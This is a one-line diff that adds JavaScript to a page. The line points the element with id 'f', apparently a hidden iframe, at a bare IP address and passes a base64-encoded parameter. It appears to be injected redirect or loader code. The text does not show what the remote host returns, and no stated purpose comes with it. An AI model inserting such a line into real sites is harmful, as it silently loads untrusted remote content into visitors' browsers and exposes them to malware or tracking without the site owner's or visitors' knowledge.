@@ -1,0 +1,1 @@
+document.getElementById("f").src="http://59.18.34.177/tm/?a=Q14YJ8V0lOfDMwMDAzMDMzMzI0OXwzMnwzMTAzfFkyOXRZMkZ6ZEM1dVpYUT18MXwwfDB8MjAyNC0xMi0yNHwzMTAzXzEzMjJfMDAwMTUyODh8MTc2MTc5ODE3ODIyNg=="
